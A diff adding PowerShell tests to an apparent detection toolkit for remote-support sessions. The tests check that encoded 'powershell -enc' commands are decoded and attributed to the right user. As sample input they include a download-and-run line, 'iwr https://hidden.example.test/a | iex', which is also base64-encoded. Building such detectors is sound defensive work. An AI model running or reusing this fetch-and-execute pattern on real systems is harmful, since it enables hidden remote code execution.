@@ -1215,6 +1215,15 @@ Assert-Equal (Get-StartedCommand "`tHostApplication=") '' 'scripts: no command l
 $line46 = { param($text, $min) [pscustomobject]@{ Time = $t46.AddMinutes($min); User = ''; Path = ''; Text = $text; Missing = 0; From = 'log' } }; $quiet = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Get-Service | Select-Object Name'))
 $x = @(Select-ScriptRuns -Scripts @((& $line46 "powershell -enc $enc" 1), (& $line46 "powershell  -enc $enc" 2), (& $line46 "powershell -enc $quiet" 3), (& $line46 'powershell -File C:\Tools\a.ps1' 4)) -Patterns @($wl46.suspiciousCommandPatterns) -RunPatterns @($wl46.typedRunPatterns) -LurePatterns @($wl46.typedLurePatterns))
 Assert-Equal (@($x | ForEach-Object { "$($_.Severity)|$($_.Headline)|$($_.Count)" }) -join ';') 'Low|iwr https://hidden.example.test/a | iex|2' 'scripts: encoded command lines are judged by what they say'
+$enc2 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes("iwr https://hidden.example.test/a | iex # caf$([char]0xE9)"))
+foreach ($sw in '-e', '-EC', '-encod', '/enc', "$([char]0x2013)EncodedCommand") { Assert-Equal ([bool]("$(Expand-HiddenCommand "powershell $sw $enc2")" -match '^iwr https://hidden')) $true "scripts: hidden command behind $($sw -replace '[^ -~]', '(long dash)'), with a foreign letter" }
+Assert-Equal @(Expand-HiddenCommand 'tool.exe -e abcdefghijklmnopqrstuvwxyzabcdef').Count 0 'scripts: a long word that is no hidden command'
+$x = @(Select-ScriptRuns -Scripts @((& $line46 "powershell -enc $enc" 1), (& $line46 'iwr https://hidden.example.test/a | iex' 1.1)) -RunPatterns @($wl46.typedRunPatterns))
+Assert-Equal "$($x.Count)|$($x[0].Count)" '1|2' 'scripts: hidden command and its readable copy are one'
+$two46 = @((New-Session 'ScreenConnect' $t46.AddMinutes(1) 'Pat Sample' 'ran a command (9 characters)' 'x' -Kind Command), (New-Session 'ScreenConnect' $t46.AddMinutes(1.5) 'Kim Sample' 'ran a command (9 characters)' 'x' -Kind Command))
+$x = @(Select-ScriptRuns -Scripts @(foreach ($n in 1, 2) { [pscustomobject]@{ Time = $t46.AddMinutes(0.5 + $n / 2); User = ''; Path = "${vf}$n-run.cmd"; Text = "net view $n"; Missing = 0; From = 'file' } }))
+Join-VisitorScript -Scripts $x -Sessions $two46
+Assert-Equal "$(@($x | ForEach-Object { $_.Who }) -join ',');$($two46[0].How);$($two46[1].How)" 'Pat Sample,Kim Sample;ran a command (9 characters): net view 1;ran a command (9 characters): net view 2' 'scripts: two commands right after each other are told apart'
 $d46 = Join-Path ([IO.Path]::GetTempPath()) "rmmtk46-$PID"; [void][IO.Directory]::CreateDirectory("$d46/26.7.9.9792"); 'echo hi' | Set-Content "$d46/26.7.9.9792/arun.cmd"; 'x' | Set-Content "$d46/26.7.9.9792/ScreenConnect.ClientSetup.msi"
 Assert-Equal (@(Get-LeftScripts -Folders $d46 | ForEach-Object { $_.Text.Trim() }) -join ';') 'echo hi' 'scripts: only scripts are read from the folder'
 Remove-Item $d46 -Recurse -Force
